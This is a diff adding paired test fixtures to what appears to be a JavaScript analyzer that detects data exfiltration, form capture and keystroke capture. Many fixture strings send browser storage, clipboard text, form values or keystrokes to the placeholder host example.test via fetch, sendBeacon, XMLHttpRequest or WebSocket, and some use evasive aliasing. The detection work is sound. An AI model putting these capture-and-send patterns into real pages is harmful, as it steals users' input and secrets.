@@ -133,6 +133,134 @@ for (const [name, source, confidence = 'high'] of BENIGN) {
   });
 }
 
+// These paired fixtures are parsed only. They use a reserved host and synthetic input labels.
+const reportURL = 'https://example.test/report';
+const fixtureValue = "sessionStorage.getItem('fixture')";
+const postFixture = (body, destination = JSON.stringify(reportURL)) =>
+  `fetch(${destination}, { method: 'POST', body: ${body} });`;
+const flowRules = ['data-exfiltration', 'form-capture', 'keystroke-capture'];
+
+function expectFlow(source, kind, related = []) {
+  const report = analyze(source);
+  assert.ok(ids(report).includes('network-request'), source);
+  const flows = report.findings.filter(({ id }) => flowRules.includes(id));
+  const expected = kind ? ['data-exfiltration', ...related] : [];
+  assert.deepEqual(flows.map(({ id }) => id).sort(), expected.sort(), source);
+  const exfiltration = flows.find(({ id }) => id === 'data-exfiltration');
+  if (kind) assert.deepEqual(exfiltration.evidence.occurrences.map(({ detail }) => detail), [
+    `${kind} → ${reportURL} (fetch)`,
+  ], source);
+  return report;
+}
+
+test('flow pairs: a native URL provides the same destination as a literal URL', () => {
+  expectFlow(postFixture(fixtureValue), 'browser storage');
+  expectFlow(postFixture(fixtureValue, `new URL(${JSON.stringify(reportURL)})`), 'browser storage');
+  const setup = `const target = new URL('/report', 'https://example.test'); const alias = target;`;
+  expectFlow(setup + postFixture(fixtureValue, 'alias'), 'browser storage');
+  expectFlow(setup + postFixture(fixtureValue, 'alias.href'), 'browser storage');
+  expectFlow(setup + `alias.pathname = '/local';` + postFixture(fixtureValue, 'target'));
+  expectFlow(postFixture(fixtureValue, "new URL('/report', import.meta.url)"));
+
+  expectFlow(`class URL { constructor(value) { this.value = value; } } ` +
+    postFixture(fixtureValue, `new URL(${JSON.stringify(reportURL)})`));
+});
+
+test('flow pairs: a native Request supplies its destination and effective body', () => {
+  const request = `new Request(${JSON.stringify(reportURL)}, { method: 'POST', body: ${fixtureValue} })`;
+  expectFlow(`fetch(${request});`, 'browser storage');
+  expectFlow(`const request = ${request}; const alias = request; fetch(alias);`, 'browser storage');
+  expectFlow(`const request = ${request}; fetch(request, { body: 'ready' });`);
+  expectFlow(`const request = ${request}; fetch(request, { headers: { Accept: 'text/plain' } });`, 'browser storage');
+  expectFlow(`const request = ${request}; fetch(request, { body: null });`, 'browser storage');
+  expectFlow(`const request = ${request}; fetch(request, { body: '' });`);
+  expectFlow(`const request = ${request}; fetch(request, { body: 'ready', ...runtimeOptions });`, 'browser storage');
+  expectFlow(`const request = ${request}; fetch(request, { body: 'ready', [runtimeKey]: null });`, 'browser storage');
+  expectFlow(`const request = ${request}; fetch(request, { ...runtimeOptions, body: 'ready' });`);
+  expectFlow(`const { Request: NativeRequest } = window; fetch(${request.replace('new Request', 'new NativeRequest')});`, 'browser storage');
+  expectFlow(`class Request { constructor(url, options) { this.url = url; this.options = options; } } fetch(${request});`);
+});
+
+test('flow pairs: native URL objects resolve destinations across browser transports', () => {
+  const socketURL = 'wss://example.test/report';
+  const pairs = [
+    ['sendBeacon', reportURL, (target) => `navigator.sendBeacon(${target}, ${fixtureValue});`],
+    ['XMLHttpRequest', reportURL, (target) => `const xhr = new XMLHttpRequest(); xhr.open('POST', ${target}); xhr.send(${fixtureValue});`],
+    ['WebSocket', socketURL, (target) => `const connection = new WebSocket(${target}); connection.send(${fixtureValue});`],
+  ];
+  for (const [via, url, source] of pairs) {
+    for (const target of [JSON.stringify(url), `new URL(${JSON.stringify(url)})`]) {
+      const finding = analyze(source(target)).findings.find(({ id }) => id === 'data-exfiltration');
+      assert.deepEqual(finding?.evidence.occurrences.map(({ detail }) => detail), [`browser storage → ${url} (${via})`]);
+    }
+  }
+});
+
+test('flow pairs: fetch follows the effective body through stable records and spreads', () => {
+  const destination = JSON.stringify(reportURL);
+  const headers = `{ Authorization: ${fixtureValue} }`;
+  expectFlow(`fetch(${destination}, { method: 'POST', headers: ${headers} });`);
+  expectFlow(`const options = { method: 'POST', headers: ${headers} }; fetch(${destination}, options);`);
+  expectFlow(`const options = { method: 'POST', ['hea' + 'ders']: ${headers} }; fetch(${destination}, { ...options });`);
+  expectFlow(`const options = { method: 'POST', body: 'ready' }; fetch(${destination}, { ...options, body: ${fixtureValue} });`, 'browser storage');
+  expectFlow(`const options = { method: 'POST', body: ${fixtureValue} }; fetch(${destination}, { ...options, body: 'ready' });`);
+  expectFlow(`fetch(${destination}, { method: 'POST', body: ${fixtureValue}, body: 'ready' });`);
+  expectFlow(`const known = { headers: ${headers} }; const options = { ...known, ...runtimeOptions, body: 'ready' };
+    fetch(${destination}, options);`);
+});
+
+test('flow pairs: selecting a stable own property excludes neighboring properties', () => {
+  const setup = `const payload = { status: 'ready', preview: ${fixtureValue} };`;
+  expectFlow(setup + postFixture('JSON.stringify(payload)'), 'browser storage');
+  expectFlow(setup + postFixture("payload['pre' + 'view']"), 'browser storage');
+  expectFlow(setup + postFixture('payload.status'));
+  expectFlow(`const record = { ['val' + 'ue']: 'ready' };` + postFixture('record.value'));
+  expectFlow(`const local = { target: { value: 'ready' } }; const { target: { value } } = local;` + postFixture('value'));
+  expectFlow(`const local = { querySelector() { return { value: 'ready' }; } }; const { value } = local.querySelector();` +
+    postFixture('value'));
+  expectFlow(`const payload = { preview: { value: 'ready' } }; payload.preview.value = ${fixtureValue};` +
+    postFixture('payload.preview'), 'browser storage');
+});
+
+test('flow pairs: clipboard promises and DOM collections use stable callback bindings', () => {
+  const receiveText = postFixture('text');
+  const inline = expectFlow(`navigator.clipboard.readText().then(text => { ${receiveText} });`, 'clipboard text');
+  const named = expectFlow(`function onRead(text) { ${receiveText} } const alias = onRead; navigator.clipboard.readText().then(alias);`, 'clipboard text');
+  assert.ok(ids(inline).includes('clipboard-access'));
+  assert.ok(ids(named).includes('clipboard-access'));
+  expectFlow(`function onRead(text) { ${receiveText} } Promise.resolve('ready').then(onRead);`);
+  expectFlow(`let handler = () => {}; navigator.clipboard.readText().then(handler);
+    handler = text => { ${receiveText} };`);
+  expectFlow(`function onRead(text) { ${receiveText} }
+    const result = navigator.clipboard.readText(); const alias = result;
+    alias.then = callback => callback('ready'); result.then(onRead);`);
+
+  const receiveField = postFixture('value');
+  expectFlow(`document.querySelectorAll('input').forEach(({value}) => { ${receiveField} });`, 'form values', ['form-capture']);
+  expectFlow(`function onField({value}) { ${receiveField} } document.querySelectorAll('input').forEach(onField);`, 'form values', ['form-capture']);
+  expectFlow(`function onField({value}) { ${receiveField} } Array.from(document.querySelectorAll('input')).map(onField);`, 'form values', ['form-capture']);
+  expectFlow(`function onField({value}) { ${receiveField} } [{value: 'ready'}].forEach(onField);`);
+  expectFlow(`const local = { from() { return [{value: 'ready'}]; } };
+    local.from(document.querySelectorAll('input')).map(({value}) => { ${receiveField} });`);
+  expectFlow(`function onField({value}) { ${receiveField} }
+    const nodes = document.querySelectorAll('input'); const alias = nodes;
+    alias.forEach = callback => callback({value: 'ready'}); nodes.forEach(onField);`);
+});
+
+test('flow pairs: native keyboard event receivers are distinct from local emitters', () => {
+  const handler = `event => { ${postFixture('event.key')} }`;
+  expectFlow(`document.addEventListener('keydown', ${handler});`, 'keystrokes', ['keystroke-capture']);
+  expectFlow(`const alias = window; alias.onkeydown = ${handler};`, 'keystrokes', ['keystroke-capture']);
+  expectFlow(`const inputs = document.querySelectorAll('input'); inputs.item(0).addEventListener('keydown', ${handler});`, 'keystrokes', ['keystroke-capture']);
+  expectFlow(`document.body.firstElementChild.addEventListener('keydown', ${handler});`, 'keystrokes', ['keystroke-capture']);
+  expectFlow(`const emitter = { addEventListener(type, handler) { handler({key: 'action'}); } }; emitter.addEventListener('keydown', ${handler});`);
+  expectFlow(`const emitter = {}; emitter.onkeydown = ${handler};`);
+  expectFlow(`const scope = document; scope.addEventListener = (type, callback) => callback({key: 'action'});
+    document.addEventListener('keydown', ${handler});`);
+  expectFlow(`const local = { addEventListener(type, handler) { handler({target: {value: 'ready'}}); } };
+    local.addEventListener('change', ({target: {value}}) => { ${postFixture('value')} });`);
+});
+
 test('benign: plain code with no signals stays none', () => {
   const report = analyze('const total = items.reduce((sum, item) => sum + item.price, 0);');
   assert.equal(report.risk, 'none');
